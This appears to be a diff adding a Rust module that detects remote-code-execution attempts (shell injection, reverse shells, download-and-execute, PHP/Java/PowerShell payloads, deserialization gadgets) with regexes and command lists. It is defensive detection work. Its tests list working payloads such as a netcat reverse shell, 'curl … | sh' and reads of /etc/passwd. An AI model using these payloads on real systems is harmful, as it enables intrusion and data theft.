@@ -1,0 +1,664 @@
+//! Remote code execution: shell command injection (metacharacter + known command + shell-looking
+//! argument), command substitution, reverse shells, download-and-execute, PowerShell/cmd, PHP /
+//! Python / Node / Java code primitives, and serialized-object markers.
+
+use super::Hit;
+use super::rules::Rule;
+use regex::Regex;
+
+/// Commands that are suspicious on their own after a shell metacharacter.
+const STRONG: &[&str] = &[
+    "id",
+    "whoami",
+    "uname",
+    "ifconfig",
+    "ipconfig",
+    "systeminfo",
+    "hostname",
+    "netstat",
+    "tasklist",
+    "pwd",
+    "ls",
+    "dir",
+    "env",
+    "printenv",
+    "ps",
+    "lsb_release",
+    "getent",
+    "groups",
+    "ver",
+    "w",
+    "last",
+    "arp",
+];
+
+/// Commands that need a shell-looking argument (path, flag, number, URL, redirection).
+const ARGCMD: &[&str] = &[
+    "cat",
+    "more",
+    "less",
+    "head",
+    "tail",
+    "nl",
+    "tac",
+    "wget",
+    "curl",
+    "nc",
+    "ncat",
+    "netcat",
+    "ping",
+    "nslookup",
+    "dig",
+    "rm",
+    "chmod",
+    "chown",
+    "echo",
+    "printf",
+    "bash",
+    "sh",
+    "zsh",
+    "ksh",
+    "dash",
+    "csh",
+    "tcsh",
+    "python",
+    "python2",
+    "python3",
+    "perl",
+    "ruby",
+    "php",
+    "node",
+    "lua",
+    "sleep",
+    "type",
+    "net",
+    "powershell",
+    "pwsh",
+    "cmd",
+    "certutil",
+    "bitsadmin",
+    "base64",
+    "find",
+    "awk",
+    "telnet",
+    "touch",
+    "cp",
+    "mv",
+    "kill",
+    "killall",
+    "xterm",
+    "socat",
+    "mkfifo",
+    "tftp",
+    "ftp",
+    "scp",
+    "ssh",
+    "nohup",
+    "timeout",
+    "sudo",
+    "su",
+    "crontab",
+    "wmic",
+    "reg",
+    "rundll32",
+    "regsvr32",
+    "mshta",
+    "cscript",
+    "wscript",
+    "busybox",
+    "openssl",
+    "xxd",
+    "od",
+    "strings",
+    "java",
+    "gcc",
+    "uname",
+    "id",
+    "ls",
+    "dir",
+    "whoami",
+    "nmap",
+    "sort",
+    "uniq",
+    "grep",
+    "egrep",
+    "cut",
+    "tr",
+    "rev",
+    "expr",
+    "eval",
+    "exec",
+    "export",
+];
+
+pub struct Rce {
+    ifs: Regex,
+    reverse: Regex,
+    download: Regex,
+    powershell: Regex,
+    wincmd: Regex,
+    php_exec: Regex,
+    php_eval: Regex,
+    php_misc: Regex,
+    script: Regex,
+    java: Regex,
+    php_deser: Regex,
+    gadget: Regex,
+    shellshock: Regex,
+    webshell: Regex,
+}
+
+fn re(s: &str) -> Regex {
+    Regex::new(s).unwrap_or_else(|e| panic!("bad regex {s}: {e}"))
+}
+
+impl Rce {
+    pub fn new() -> Self {
+        Rce {
+            ifs: re(r"\$\{ifs\}|\$ifs\b|\$ifs\$"),
+            reverse: re(concat!(
+                r"/dev/(?:tcp|udp)/|\b(?:nc|ncat|netcat)(?:\.exe)?\b[^\n|;&]{0,80}\s-[a-z]*[ec]\b|\bmkfifo\s+/tmp/",
+                r"|\b(?:ba)?sh\s+-i\b.{0,30}(?:>&|2>&1|\|)|\bsocat\b.{0,60}\b(?:exec|system|tcp|tcp-connect|openssl):",
+                r"|\bpython[23]?\s+-c\s*['\x22].{0,120}(?:socket|pty\.spawn|subprocess|os\.dup2)",
+                r"|\bperl\s+-e\s*['\x22].{0,80}socket|\bphp\s+-r\s*['\x22].{0,80}fsockopen|\bruby\s+-rsocket",
+                r"|\btelnet\s+\S+\s+\d+\s*\|\s*/bin/(?:ba)?sh"
+            )),
+            download: re(concat!(
+                r"\b(?:curl|wget|fetch)\b[^\n]{0,200}?\|\s*(?:sudo\s+)?(?:/bin/|/usr/bin/)?(?:ba|z|k|da)?sh\b",
+                r"|\b(?:curl|wget)\b[^\n]{0,200}?\|\s*(?:python[23]?|perl|php|ruby|node)\b",
+                r"|\b(?:wget|curl)\b[^\n]{0,200}?(?:\s-o\s*|\s-O\s*|>\s*)/(?:tmp|dev/shm|var/tmp)/",
+                r"|\bchmod\s+(?:\+x|[0-7]{3,4})\s+/(?:tmp|dev/shm|var/tmp)/",
+                r"|\b(?:wget|curl)\s+(?:-[a-z]+\s+)*(?:https?|ftp)://\S+\s*(?:;|&&)\s*(?:sh|bash|chmod|\./)"
+            )),
+            powershell: re(concat!(
+                r"\b(?:powershell|pwsh)(?:\.exe)?\b[^\n]{0,120}?\s[-/](?:e|en|enc|enco|encod|encodedcommand|ec|nop|noprofile|noni|noninteractive|w\s+h|w\s+hidden|windowstyle\s+hidden|ep\s+bypass|exec\s+bypass|executionpolicy\s+bypass|c|command)\b",
+                r"|\biex\s*\(|\binvoke-expression\b|\.downloadstring\s*\(|\.downloadfile\s*\(|new-object\s+(?:system\.)?net\.webclient",
+                r"|\[system\.convert\]::frombase64string|invoke-webrequest[^\n|]{0,200}\|\s*iex\b|\biwr\b[^\n|]{0,200}\|\s*iex\b"
+            )),
+            wincmd: re(concat!(
+                r"\bcmd(?:\.exe)?\s*/[ck]\s|\bcertutil(?:\.exe)?\s+-urlcache|\bbitsadmin(?:\.exe)?\s+/transfer",
+                r"|\bmshta(?:\.exe)?\s+(?:https?|javascript|vbscript):|\bregsvr32(?:\.exe)?\s+/s\s+/n\s+/u\s+/i:",
+                r"|\brundll32(?:\.exe)?\s+javascript:"
+            )),
+            php_exec: re(
+                r#"(?:^|[^.\w$>])(?:system|exec|shell_exec|passthru|popen|proc_open|pcntl_exec)\s*\(\s*(?:['"`$]|chr\s*\(|base64_decode|str_rot13)"#,
+            ),
+            php_eval: re(
+                r#"(?:^|[^.\w$>])(?:eval|assert)\s*\(\s*(?:\$_|\$\w+\s*\)|base64_decode|gzinflate|gzuncompress|str_rot13|stripslashes|hex2bin|['"]\s*(?:system|exec|passthru|shell_exec|phpinfo|echo|print|die|file_put_contents|\$_|`))"#,
+            ),
+            php_misc: re(concat!(
+                r"<\?php|<\?=|\bphpinfo\s*\(\s*\)|\bcreate_function\s*\(",
+                r#"|\b(?:include|require)(?:_once)?\s*\(?\s*['"]?(?:https?|ftp|php|data|expect|zip|phar)://"#,
+                r#"|\bcall_user_func(?:_array)?\s*\(\s*['"]?(?:system|exec|passthru|assert|shell_exec)"#,
+                r"|\$_(?:get|post|request|cookie)\s*\[[^\]]{0,40}\]\s*\)\s*;"
+            )),
+            script: re(concat!(
+                r"__import__\s*\(|\bos\.(?:system|popen|exec[lv]p?e?|spawn[lv]p?e?)\s*\(",
+                r"|\bsubprocess\.(?:call|run|popen|check_output|check_call|getoutput|getstatusoutput)\s*\(",
+                r"|\bimportlib\.import_module\s*\(|\beval\s*\(\s*compile\s*\(|\bexec\s*\(\s*['\x22]import\s",
+                r#"|require\s*\(\s*['"`]child_process['"`]\s*\)|\bchild_process\b|process\.mainmodule|process\.binding\s*\("#,
+                r#"|\.constructor\s*\(\s*['"]return\s+process|\b(?:exec|spawn)sync\s*\(|\bkernel\.(?:exec|system|spawn)\b|\bio\.popen\s*\("#,
+            )),
+            java: re(concat!(
+                r"java\.lang\.(?:runtime|processbuilder)\b|getruntime\s*\(\s*\)\s*\.\s*exec|\bnew\s+processbuilder\s*\(",
+                r"|#_memberaccess|@ognl\.ognlcontext|ognlcontext|#context\s*\[|%\{\s*\(?\s*#|\(#[a-z_]+\s*=|@java\.lang\.",
+                r"|\bt\s*\(\s*java\.|class\.module\.classloader|\bclass\.classloader|\.getclass\s*\(\s*\)\s*\.\s*forname\s*\(",
+                r"|javax\.script\.scriptenginemanager|\bscriptenginemanager\s*\("
+            )),
+            php_deser: re(r#"(?:^|[;{\s"'|])[oc]:\d+:"[a-z_\\][a-z0-9_\\]*":\d+:\{"#),
+            gadget: re(concat!(
+                r#"["']?[$@_]{1,2}type["']?\s*:\s*["'](?:system\.|microsoft\.|com\.sun\.|org\.apache\.|java\.|javax\.|com\.mchange|org\.springframework)"#,
+                r"|!!python/(?:object|name|module|apply)|!!(?:javax|java|com\.sun|org\.apache)\.|!ruby/(?:object|hash)|tag:yaml\.org,2002:python/",
+                r"|\bc(?:os|posix|subprocess|__builtin__|builtins)\n(?:system|popen|eval|exec|call|check_output)\n",
+                r"|system\.windows\.data\.objectdataprovider|system\.diagnostics\.process,|typeconfusedelegate"
+            )),
+            shellshock: re(r"\(\s*\)\s*\{\s*(?::\s*;|[a-z_]+\s*;)?\s*\}\s*;"),
+            webshell: re(concat!(
+                r"<\?php|<\?=|<%@\s*page[^%]{0,200}%>[\s\S]{0,4000}(?:runtime|processbuilder|exec)",
+                r#"|<%[\s\S]{0,400}request\.getparameter[\s\S]{0,400}(?:exec|runtime)|<script\s+runat\s*=\s*["']?server|eval\s*\(\s*request\s*[\(\.\[]"#
+            )),
+        }
+    }
+
+    /// `text` keeps original case (needed for base64 markers); `lower` is its ASCII-lowercased twin.
+    pub fn scan(&self, text: &str, lower: &str, name: &str, shell: bool, out: &mut Vec<Hit>) {
+        let b = lower.as_bytes();
+        let push = |out: &mut Vec<Hit>, rule: Rule, m: regex::Match| {
+            out.push(Hit {
+                rule,
+                start: m.start(),
+                end: m.end(),
+            })
+        };
+
+        if shell {
+            shell_commands(lower, out);
+            if lower.contains("$(") || memchr::memchr(b'`', b).is_some() {
+                substitution(lower, out);
+            }
+            if (lower.contains("$ifs") || lower.contains("${ifs}"))
+                && let Some(m) = self.ifs.find(lower)
+            {
+                push(out, Rule::RceIfs, m);
+            }
+            if let Some(m) = self.reverse.find(lower) {
+                push(out, Rule::RceReverseShell, m);
+            }
+            if (lower.contains("curl")
+                || lower.contains("wget")
+                || lower.contains("fetch")
+                || lower.contains("chmod"))
+                && let Some(m) = self.download.find(lower)
+            {
+                push(out, Rule::RceDownloadExec, m);
+            }
+            if let Some(m) = self.wincmd.find(lower) {
+                push(out, Rule::RceWindowsCmd, m);
+            }
+        }
+        if (lower.contains("() {") || lower.contains("(){") || lower.contains("( ) {"))
+            && let Some(m) = self.shellshock.find(lower)
+        {
+            push(out, Rule::RceShellshock, m);
+        }
+        if let Some(m) = self.powershell.find(lower) {
+            push(out, Rule::RcePowershell, m);
+        }
+        if (memchr::memchr(b'(', b).is_some() || lower.contains("<?") || lower.contains("$_"))
+            && let Some(m) = self
+                .php_exec
+                .find(lower)
+                .or_else(|| self.php_eval.find(lower))
+                .or_else(|| self.php_misc.find(lower))
+        {
+            push(out, Rule::RcePhpCode, m);
+        }
+        if let Some(m) = self.script.find(lower) {
+            push(out, Rule::RceScriptCode, m);
+        }
+        if let Some(m) = self.java.find(lower) {
+            push(out, Rule::RceJavaExpr, m);
+        }
+        deser_markers(text, lower, out);
+        if (lower.contains(":\"") || lower.contains(":{"))
+            && let Some(m) = self.php_deser.find(lower)
+        {
+            push(out, Rule::RcePhpDeser, m);
+        }
+        if (lower.contains("type")
+            || lower.contains('!')
+            || lower.contains('\n')
+            || lower.contains("system."))
+            && let Some(m) = self.gadget.find(lower)
+        {
+            push(out, Rule::RceGadgetDeser, m);
+        }
+        if matches!(name, "$type" | "@type" | "__type") {
+            let l = lower.trim_start();
+            if [
+                "system.",
+                "microsoft.",
+                "com.sun.",
+                "org.apache.",
+                "java.",
+                "javax.",
+                "org.springframework",
+                "com.mchange",
+            ]
+            .iter()
+            .any(|p| l.starts_with(p))
+            {
+                out.push(Hit {
+                    rule: Rule::RceGadgetDeser,
+                    start: 0,
+                    end: lower.len().min(80),
+                });
+            }
+        }
+    }
+
+    /// Restricted checks for uploaded file content / binary bodies.
+    pub fn scan_file(&self, text: &str, lower: &str, out: &mut Vec<Hit>) {
+        if let Some(m) = self.webshell.find(lower) {
+            out.push(Hit {
+                rule: Rule::RceWebshellUpload,
+                start: m.start(),
+                end: m.end(),
+            });
+        }
+        deser_markers(text, lower, out);
+    }
+}
+
+fn deser_markers(text: &str, lower: &str, out: &mut Vec<Hit>) {
+    let tb = text.as_bytes();
+    for marker in [&b"rO0AB"[..], &b"AAEAAAD/////"[..]] {
+        let mut from = 0;
+        while let Some(p) = memchr::memmem::find(&tb[from..], marker) {
+            let at = from + p;
+            let prev_ok = at == 0
+                || !(tb[at - 1].is_ascii_alphanumeric()
+                    || tb[at - 1] == b'+'
+                    || tb[at - 1] == b'/');
+            if prev_ok {
+                out.push(Hit {
+                    rule: Rule::RceJavaDeser,
+                    start: at,
+                    end: at + marker.len() + 16,
+                });
+                return;
+            }
+            from = at + 1;
+        }
+    }
+    let lb = lower.as_bytes();
+    let mut from = 0;
+    while let Some(p) = memchr::memmem::find(&lb[from..], b"aced0005") {
+        let at = from + p;
+        if at == 0 || !lb[at - 1].is_ascii_hexdigit() {
+            out.push(Hit {
+                rule: Rule::RceJavaDeser,
+                start: at,
+                end: at + 24,
+            });
+            return;
+        }
+        from = at + 1;
+    }
+}
+
+fn is_ws(c: u8) -> bool {
+    matches!(c, b' ' | b'\t' | b'\n' | b'\r' | 0x0b | 0x0c)
+}
+
+/// Skip whitespace and shell whitespace substitutes (`${IFS}`, `$IFS$9`, `{`, `<`).
+fn skip_space(b: &[u8], mut i: usize) -> (usize, bool) {
+    let start = i;
+    loop {
+        if i < b.len() && is_ws(b[i]) {
+            i += 1;
+        } else if b[i..].starts_with(b"${ifs}") {
+            i += 6;
+        } else if b[i..].starts_with(b"$ifs") {
+            i += 4;
+            if b[i..].starts_with(b"$9") {
+                i += 2;
+            }
+        } else {
+            break;
+        }
+    }
+    (i, i > start)
+}
+
+/// Read a command word starting at `i`; returns (basename without quotes/escapes, end).
+fn read_command(b: &[u8], i: usize) -> (String, usize) {
+    let mut j = i;
+    while j < b.len()
+        && (b[j].is_ascii_alphanumeric()
+            || matches!(
+                b[j],
+                b'_' | b'.' | b'/' | b'\\' | b'\'' | b'"' | b'-' | b':'
+            ))
+    {
+        // Stop at a quote that is followed by whitespace (end of a quoted token).
+        j += 1;
+        if j - i > 64 {
+            break;
+        }
+    }
+    let raw = &b[i..j];
+    // Basename split on '/', and on '\' when it looks like a Windows path.
+    let s = String::from_utf8_lossy(raw);
+    let mut name: String = s.rsplit('/').next().unwrap_or("").to_string();
+    if name.contains(":\\") || name.matches('\\').count() > 1 {
+        name = name.rsplit('\\').next().unwrap_or("").to_string();
+    }
+    let name: String = name
+        .chars()
+        .filter(|c| !matches!(c, '\'' | '"' | '\\'))
+        .collect();
+    let name = name.strip_suffix(".exe").unwrap_or(&name).to_string();
+    (name, j)
+}
+
+/// `x.attacker.example`, `10.0.0.1`: hostname-shaped argument for network commands.
+fn arg_is_host(b: &[u8], i: usize) -> bool {
+    let mut j = i;
+    let mut dots = 0;
+    while j < b.len() && (b[j].is_ascii_alphanumeric() || b[j] == b'-' || b[j] == b'.') {
+        if b[j] == b'.' {
+            if j == i || j + 1 >= b.len() || !b[j + 1].is_ascii_alphanumeric() {
+                return false;
+            }
+            dots += 1;
+        }
+        j += 1;
+    }
+    dots >= 1 && j > i
+}
+
+fn arg_looks_shell(b: &[u8], i: usize) -> bool {
+    if i >= b.len() {
+        return false;
+    }
+    let c = b[i];
+    if matches!(
+        c,
+        b'/' | b'-'
+            | b'.'
+            | b'~'
+            | b'$'
+            | b'\\'
+            | b'\''
+            | b'"'
+            | b'>'
+            | b'<'
+            | b'%'
+            | b'{'
+            | b'`'
+            | b'*'
+    ) || c.is_ascii_digit()
+    {
+        return true;
+    }
+    let rest = &b[i..];
+    rest.starts_with(b"http")
+        || rest.starts_with(b"ftp:")
+        || (rest.len() > 2
+            && rest[1] == b':'
+            && rest[0].is_ascii_alphabetic()
+            && matches!(rest[2], b'\\' | b'/'))
+}
+
+fn shell_commands(lower: &str, out: &mut Vec<Hit>) {
+    let b = lower.as_bytes();
+    let mut i = 0;
+    while i < b.len() {
+        let c = b[i];
+        let is_meta = matches!(c, b';' | b'|' | b'&' | b'\n' | b'\r');
+        if !is_meta {
+            i += 1;
+            continue;
+        }
+        let meta_at = i;
+        let mut k = i + 1;
+        while k < b.len() && matches!(b[k], b'|' | b'&' | b';') {
+            k += 1;
+        }
+        i = k;
+        let (mut k, _) = skip_space(b, k);
+        // Grouping / substitution openers.
+        while k < b.len() && matches!(b[k], b'{' | b'(' | b'`' | b'!') {
+            k += 1;
+        }
+        let (k2, _) = skip_space(b, k);
+        k = k2;
+        if k >= b.len()
+            || !(b[k].is_ascii_alphabetic() || b[k] == b'/' || b[k] == b'\\' || b[k] == b'.')
+        {
+            continue;
+        }
+        let (name, end) = read_command(b, k);
+        if name.is_empty() {
+            continue;
+        }
+        let strong = STRONG.contains(&name.as_str());
+        let argcmd = ARGCMD.contains(&name.as_str());
+        if !strong && !argcmd {
+            continue;
+        }
+        let (after, spaced) = skip_space(b, end);
+        let brace_arg = end < b.len() && b[end] == b',';
+        let hit = if strong {
+            after >= b.len()
+                || matches!(
+                    b[after],
+                    b'-' | b'/'
+                        | b';'
+                        | b'|'
+                        | b'&'
+                        | b'#'
+                        | b'>'
+                        | b'<'
+                        | b'`'
+                        | b')'
+                        | b'\''
+                        | b'"'
+                        | b'$'
+                        | b'}'
+                        | b'\n'
+                )
+        } else {
+            let arg_at = if brace_arg { end + 1 } else { after };
+            let net = matches!(
+                name.as_str(),
+                "nslookup"
+                    | "dig"
+                    | "ping"
+                    | "curl"
+                    | "wget"
+                    | "nc"
+                    | "ncat"
+                    | "telnet"
+                    | "ssh"
+                    | "host"
+            );
+            (spaced || brace_arg) && (arg_looks_shell(b, arg_at) || net && arg_is_host(b, arg_at))
+                || end < b.len() && b[end] == b'<'
+        };
+        if hit {
+            out.push(Hit {
+                rule: Rule::RceShellCommand,
+                start: meta_at,
+                end: (after + 24).min(b.len()),
+            });
+            return;
+        }
+    }
+}
+
+fn substitution(lower: &str, out: &mut Vec<Hit>) {
+    let b = lower.as_bytes();
+    // $( cmd ... )
+    let mut from = 0;
+    while let Some(p) = memchr::memmem::find(&b[from..], b"$(") {
+        let at = from + p;
+        from = at + 2;
+        let (k, _) = skip_space(b, at + 2);
+        let (name, end) = read_command(b, k);
+        if STRONG.contains(&name.as_str()) || ARGCMD.contains(&name.as_str()) {
+            let close = b[end..].iter().position(|&c| c == b')').map(|p| end + p);
+            let jquery = close.is_some_and(|c| c + 1 < b.len() && b[c + 1] == b'.');
+            if !jquery {
+                out.push(Hit {
+                    rule: Rule::RceSubstitution,
+                    start: at,
+                    end: (end + 24).min(b.len()),
+                });
+                return;
+            }
+        }
+    }
+    // `cmd ...`
+    let ticks: Vec<usize> = memchr::memchr_iter(b'`', b).collect();
+    for pair in ticks.chunks(2) {
+        let open = pair[0];
+        let (k, _) = skip_space(b, open + 1);
+        let (name, end) = read_command(b, k);
+        let strong = STRONG.contains(&name.as_str());
+        let argcmd = ARGCMD.contains(&name.as_str());
+        if !strong && !argcmd {
+            continue;
+        }
+        let close = pair.get(1).copied().unwrap_or(b.len());
+        let glued = open == 0 || !is_ws(b[open - 1]);
+        let (after, spaced) = skip_space(b, end);
+        let args_ok = if strong {
+            after >= close || b[after] == b'-' || b[after] == b'/'
+        } else {
+            spaced && arg_looks_shell(b, after)
+        };
+        if glued && args_ok {
+            out.push(Hit {
+                rule: Rule::RceSubstitution,
+                start: open,
+                end: (close + 1).min(b.len()),
+            });
+            return;
+        }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn ids(s: &str) -> Vec<&'static str> {
+        let r = Rce::new();
+        let mut out = Vec::new();
+        r.scan(s, &s.to_ascii_lowercase(), "q", true, &mut out);
+        out.iter().map(|h| h.rule.id()).collect()
+    }
+
+    #[test]
+    fn attacks() {
+        for p in [
+            ";id",
+            "| cat /etc/passwd",
+            "$(whoami)",
+            "`id`",
+            "a && whoami",
+            ";cat${IFS}/etc/passwd",
+            "nc -e /bin/sh 10.0.0.1 4444",
+            "curl http://x.y/s.sh | sh",
+            "powershell -enc SQBFAFgA",
+            "<?php system($_GET['c']); ?>",
+            "%{(#_memberAccess=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS)}",
+            "T(java.lang.Runtime).getRuntime().exec('id')",
+            "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA",
+            "O:8:\"stdClass\":1:{s:1:\"a\";i:1;}",
+            "() { :; }; /bin/bash -c id",
+            "{\"$type\":\"System.Windows.Data.ObjectDataProvider, PresentationFramework\"}",
+            ";{cat,/etc/passwd}",
+        ] {
+            assert!(!ids(p).is_empty(), "missed {p}");
+        }
+    }
+
+    #[test]
+    fn benign() {
+        for p in [
+            "Tom & Jerry; cat videos",
+            "R&D department",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+            "Run `npm install` first",
+            "$(document).ready(function(){})",
+            "the solar system (planets)",
+            "Bring photo; ID required",
+            "salt & pepper",
+        ] {
+            assert!(ids(p).is_empty(), "FP on {p}: {:?}", ids(p));
+        }
+    }
+}
